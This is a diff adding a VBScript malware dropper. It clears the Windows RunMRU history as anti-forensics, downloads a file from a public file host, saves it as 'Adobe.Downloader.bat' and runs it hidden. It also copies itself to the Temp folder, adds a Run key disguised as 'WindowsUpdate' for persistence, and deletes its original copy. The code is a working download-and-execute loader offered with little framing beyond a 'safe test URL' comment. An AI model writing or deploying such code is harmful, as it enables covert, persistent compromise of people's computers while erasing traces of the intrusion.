@@ -1,0 +1,75 @@
+Set WshShell = CreateObject("WScript.Shell")
+Set fso = CreateObject("Scripting.FileSystemObject")
+On Error Resume Next
+
+' Clean RunMRU history (anti-forensic)
+CreateObject("WScript.Shell").RegDelete "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\"
+
+Dim downloadedFiles()
+ReDim downloadedFiles(0)
+downloadedFiles(0) = "Adobe.Downloader.bat"   ' ← Change filename if needed
+
+DownloadAllFiles
+WaitForAllFiles
+
+' Persistence: copy self to Temp + add to Run key
+currentScript = WScript.ScriptFullName
+tempScript = "C:\\Windows\\Temp\\" & fso.GetFileName(currentScript)
+If Not fso.FileExists(tempScript) Then
+    fso.CopyFile currentScript, tempScript
+End If
+WshShell.RegWrite "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\WindowsUpdate", tempScript, "REG_SZ"
+
+' Execute the downloaded .bat file hidden (no window)
+WshShell.Run "cmd.exe /c C:\\Windows\\Temp\\" & downloadedFiles(0), 0, False
+
+WScript.Sleep 300   ' Small delay to let cmd start
+fso.DeleteFile WScript.ScriptFullName   ' Self-delete original script
+
+' ────────────────────────────────────────────────
+Sub DownloadAllFiles
+    For i = 0 To UBound(downloadedFiles)
+        filename = downloadedFiles(i)
+        DownloadFile filename
+        WScript.Sleep 10
+    Next
+End Sub
+
+Sub DownloadFile(filename)
+    Set http = CreateObject("MSXML2.XMLHTTP")
+    Set stream = CreateObject("ADODB.Stream")
+    
+    ' CHANGE THIS LINE to your safe test URL
+    http.Open "GET", "https://files.catbox.moe/udopxu.zip", False   ' ← Replace here!
+    http.Send
+    
+    If http.Status = 200 Then
+        stream.Open
+        stream.Type = 1   ' adTypeBinary
+        stream.Write http.ResponseBody
+        stream.SaveToFile "C:\\Windows\\Temp\\" & filename, 2   ' 2 = overwrite
+        stream.Close
+    End If
+End Sub
+
+Sub WaitForAllFiles
+    Dim allDownloaded, attempts, maxAttempts
+    maxAttempts = 30
+    attempts = 0
+    
+    Do While attempts < maxAttempts
+        allDownloaded = True
+        For i = 0 To UBound(downloadedFiles)
+            filename = downloadedFiles(i)
+            If Not fso.FileExists("C:\\Windows\\Temp\\" & filename) Then
+                allDownloaded = False
+                Exit For
+            End If
+        Next
+        
+        If allDownloaded Then Exit Do
+        
+        WScript.Sleep 1000   ' Wait 1 second between checks
+        attempts = attempts + 1
+    Loop
+End Sub
